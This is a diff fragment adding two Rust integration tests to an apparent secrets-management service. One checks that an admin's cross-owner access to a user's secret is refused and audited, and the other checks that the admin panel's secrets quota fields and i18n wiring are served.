+async fn ac88b_cross_owner_probe_audited_secret_access_denied() {
+    let i = start_secrets_instance("e5-ac88b", false, false).await;
+    let (_n, _pw, _ck) = invited_user(&i, "ned", "ned@example.test").await;
+    let res = i.admin("POST", "/users/ned/tokens").await
+        .json(&serde_json::json!({ "name": "ned-agent" })).send().await.unwrap();
+    let ned_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    let v = mcp_tool(&i, &ned_tok, "create_secret", serde_json::json!({
+        "name": "NED_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v));
+    // admin probes ned's secret through an owner-scoped route (rotate is
+    // reachable with a Bearer, unlike the panel-only fill) -> 403 + audit
+    let res = i.admin("POST", "/secrets/NED_KEY/rotate").await.send().await.unwrap();
+    assert_eq!(res.status(), 403, "cross-owner admin probe refused: {res:?}");
+    let res = i.admin("GET", "/admin/audit?type=secret_access_denied").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["target"] == "ned/NED_KEY" && e["actor"] == "admin"),
+        "LOW-2: secret_access_denied in the ring: {page}");
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(log.contains("[audit] secret_access_denied actor=admin target=ned/NED_KEY"), "LOW-2: audit line: {log}");
+}
+
+/// MED-g1 + LOW-g5 pin: the served admin panel exposes max_secrets (column,
+/// input, PUT/POST bodies), the "coming soon" secrets bullet is a real link
+/// to /panel/secrets, i18n-c.js carries exactly one I18N_C22 with the new
+/// keys, and the secrets page loads the i18n scripts + uses data-i18n.
+#[tokio::test]
+async fn ac84b_admin_ui_exposes_max_secrets_and_secrets_page_i18n() {
+    let i = start_secrets_instance("e5-ac84b", false, false).await;
+    let res = i.admin("GET", "/panel").await.send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let html = res.text().await.unwrap();
+    assert!(html.contains("max_secrets"), "MED-g1: max_secrets in the served panel JS (PUT/POST bodies + column)");
+    assert!(html.contains("pf-secrets"), "MED-g1: pf-secrets input served");
+    assert!(html.contains("col_secrets"), "MED-g1: profiles column header key served");
+    assert!(html.contains("href=\"/panel/secrets\""), "LOW-g5: coming-soon secrets bullet is now a real link");
+    // i18n block: exactly one I18N_C22, with the new keys (conf_lint ratchet)
+    let res = i.req("GET", "/i18n-c.js").await.send().await.unwrap();
+    let js = res.text().await.unwrap();
+    assert_eq!(js.matches("const I18N_C22").count(), 1, "exactly one I18N_C22 block");
+    assert!(js.contains("col_secrets:") && js.contains("secrets_panel_link:"), "I18N_C22 keys present");
+    // the secrets page itself: i18n scripts + data-i18n wiring
+    let res = i.admin("GET", "/panel/secrets").await.send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let page = res.text().await.unwrap();
+    assert!(page.contains("/i18n-a.js") && page.contains("/i18n-c.js"), "LOW-g5: secrets page loads the i18n files");
+    assert!(page.contains("data-i18n="), "LOW-g5: secrets page uses data-i18n");
+    assert!(page.contains("applyI18n()"), "LOW-g5: translations applied on load");
+}
+
+
 // Blocking runs execute with E2E_REQUIRE_SSH=1: a missing sshd is then a
 // HARD FAILURE (panic), never a silent pass. Without it, skips are recorded
 // in the registry and reported by the end-of-run census (count + names).
